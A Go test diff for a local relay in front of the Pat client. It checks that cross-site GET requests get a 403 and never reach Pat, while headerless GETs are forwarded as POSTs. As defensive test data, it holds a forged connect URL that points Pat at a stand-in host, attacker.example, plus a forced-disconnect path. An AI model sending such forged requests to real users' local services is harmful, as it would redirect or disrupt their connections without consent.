@@ -256,29 +256,41 @@ func TestRelaySendsNoCrossOriginHeaders(t *testing.T) {
 
 // A GET another web site triggers is refused before the relay runs, so it
 // never reaches Pat. Pat v1.1.0 would refuse it as GET; the relay's POST
-// would otherwise carry it past that.
+// would otherwise carry it past that. The same GET with no browser headers
+// still goes through, as a POST.
 func TestRelayNeverForwardsACrossSiteGET(t *testing.T) {
-	for _, path := range []string{"/api/connect?via=pat&url=telnet%3A%2F%2Fx%40attacker.example%3A8772", "/api/disconnect?dirty=true"} {
-		t.Run(path, func(t *testing.T) {
-			p := newFakePatWith(t, patV110)
-			h, pat, out := relayed(t, p)
-			_ = pat.WriteJSON(map[string]any{"Status": map[string]any{"connected": true}})
-			next(t, out, "Status")
+	paths := []string{"/api/connect?via=pat&url=telnet%3A%2F%2Fx%40attacker.example%3A8772", "/api/disconnect?dirty=true"}
+	for _, rule := range patRules {
+		for _, path := range paths {
+			t.Run(rule.name+" "+path, func(t *testing.T) {
+				p := newFakePatWith(t, rule)
+				h, pat, out := relayed(t, p)
+				_ = pat.WriteJSON(map[string]any{"Status": map[string]any{"connected": true}})
+				next(t, out, "Status")
 
-			req := httptest.NewRequest("GET", path, nil)
-			req.Header.Set("Sec-Fetch-Site", "cross-site")
-			rec := httptest.NewRecorder()
-			h.ServeHTTP(rec, req)
-			if rec.Code != http.StatusForbidden {
-				t.Fatalf("status %d, want 403", rec.Code)
-			}
-			p.mu.Lock()
-			method := p.method
-			p.mu.Unlock()
-			if method != "" {
-				t.Fatalf("Pat got a %s", method)
-			}
-		})
+				req := httptest.NewRequest("GET", path, nil)
+				req.Header.Set("Sec-Fetch-Site", "cross-site")
+				rec := httptest.NewRecorder()
+				h.ServeHTTP(rec, req)
+				if rec.Code != http.StatusForbidden {
+					t.Fatalf("status %d, want 403", rec.Code)
+				}
+				p.mu.Lock()
+				method, url, dirty := p.method, p.connectURL, p.dirty
+				p.mu.Unlock()
+				if method != "" || url != "" || dirty != "" {
+					t.Fatalf("Pat got %s url=%q dirty=%q", method, url, dirty)
+				}
+
+				do(t, h, "GET", path, nil)
+				p.mu.Lock()
+				method = p.method
+				p.mu.Unlock()
+				if method != http.MethodPost {
+					t.Fatalf("a headerless GET reached Pat as %q, want POST", method)
+				}
+			})
+		}
 	}
 }
 
